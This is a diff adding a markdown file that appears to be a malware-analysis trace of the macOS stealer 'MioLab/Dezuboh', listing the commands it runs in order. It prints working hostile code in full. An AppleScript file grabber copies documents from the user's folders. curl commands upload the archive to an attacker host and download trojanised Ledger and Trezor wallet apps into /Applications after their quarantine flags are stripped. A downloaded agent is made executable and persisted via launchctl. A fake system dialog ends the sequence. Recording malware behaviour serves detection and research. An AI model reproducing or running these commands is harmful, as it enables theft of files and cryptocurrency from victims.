@@ -1,0 +1,98 @@
+# MioLab/Dezuboh runtime command trace (recovered via emulation)
+
+## system()
+
+  killall Terminal 2>/dev/null
+
+## popen() — in execution order
+
+
+system_profiler SPSoftwareDataType SPHardwareDataType SPDisplaysDataType 2>/dev/null
+
+dscl . -authonly 'victim' '' 2>/dev/null
+
+osascript -e 'on mkdir(someItem)
+	try
+		set filePosixPath to quoted form of (POSIX path of someItem)
+		do shell script "mkdir -p " & filePosixPath
+	end try
+end mkdir
+
+on filegrabber(outputDirectory, extensionsList, maxFilesSize)
+	try
+		set destinationFolderPath to POSIX file outputDirectory
+		mkdir(destinationFolderPath)
+		set bankSize to 0
+		set fileCounter to 1
+		
+		tell application "Finder"
+			try
+				set desktopFiles to every file of desktop
+				set documentsFiles to every file of folder "Documents" of (path to home folder)
+				set downloadsFiles to every file of folder "Downloads" of (path to home folder)
+				
+				repeat with aFile in (desktopFiles & documentsFiles & downloadsFiles)
+					set fileExtension to name extension of aFile
+					if fileExtension is in extensionsList then
+						set filesize to size of aFile
+						if (bankSize + filesize) < maxFilesSize then
+							try
+								set newFileName to (fileCounter as string) & "." & fileExtension
+								duplicate aFile to folder destinationFolderPath with replacing
+								set destFolderAlias to destinationFolderPath as alias
+								tell application "Finder"
+									set copiedFiles to every file of folder destFolderAlias
+									set lastCopiedFile to item -1 of copiedFiles
+									set name of lastCopiedFile to newFileName
+								end tell
+								
+								set bankSize to bankSize + filesize
+								set fileCounter to fileCounter + 1
+							end try
+						else
+							exit repeat
+						end if
+					end if
+				end repeat
+			end try
+		end tell
+	end try
+end filegrabber
+
+filegrabber("User Files", {"pdf", "txt", "rtf"}, 256 * 1024 * 1024)' 2>/dev/null
+
+ditto -c -k --sequesterRsrc '88888888888888888888888888888888' '.zip' 2>/dev/null
+
+curl --fail -X POST hxxps://fewfwfwfwfwf[.]info/api/reports/upload -F "user_id=134" -F "build_tag=Dezuboh" -F "report_file=@.zip" 2>/dev/null
+
+curl --fail --output 'ledger-wallet.zip' 'hxxps://fewfwfwfwfwf[.]info/api/download/app-bundle?name=ledger-wallet&user_id=134&arch=x86_64' 2>/dev/null
+
+xattr -c 'ledger-wallet.zip' 2>/dev/null
+
+killall -9 'Ledger Live' 2>/dev/null
+
+ditto -x -k 'ledger-wallet.zip' /Applications 2>/dev/null
+
+killall -9 'Ledger Wallet' 2>/dev/null
+
+curl --fail --output 'trezor-suite.zip' 'hxxps://fewfwfwfwfwf[.]info/api/download/app-bundle?name=trezor-suite&user_id=134&arch=x86_64' 2>/dev/null
+
+xattr -c 'trezor-suite.zip' 2>/dev/null
+
+killall -9 'Trezor Suite' 2>/dev/null
+
+ditto -x -k 'trezor-suite.zip' /Applications 2>/dev/null
+
+curl --fail --output '.agnt' 'hxxps://fewfwfwfwfwf[.]info/api/agent/download' 2>/dev/null
+
+xattr -c '.agnt' 2>/dev/null
+
+chmod +x '.agnt' 2>/dev/null
+
+defaults -currentHost write ~/Library/Preferences/ByHost/com.apple.notificationcenterui doNotDisturb -boolean true 2>/dev/null
+
+killall NotificationCenter 2>/dev/null
+
+launchctl load com.hlpr.agent.plist 2>/dev/null
+
+osascript -e 'display dialog "Your Mac does not support  application. Try reinstalling or downloading version for your  system." with title "System  Preferences" with icon 0 buttons {"ÐÐ"}' 2>/dev/null
